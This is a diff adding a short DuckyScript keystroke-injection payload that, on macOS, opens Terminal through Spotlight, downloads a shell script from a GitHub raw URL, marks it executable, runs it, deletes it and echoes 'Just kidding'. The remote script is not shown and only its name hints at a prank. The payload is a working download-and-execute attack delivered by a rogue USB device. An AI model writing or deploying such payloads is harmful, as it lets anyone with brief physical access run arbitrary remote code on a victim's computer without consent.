@@ -1,0 +1,11 @@
+DELAY 1000
+GUI SPACE
+DELAY 500
+STRING Terminal
+DELAY 500
+ENTER
+DELAY 1500
+STRING curl -s -o /tmp/pico_art.sh https://raw.githubusercontent.com/n3k0-git/ducky-assets/main/pico_art.sh && chmod +x /tmp/pico_art.sh && bash /tmp/pico_art.sh
+ENTER
+DELAY 1000
+STRING rm /tmp/pico_art.sh && echo "Just kidding"
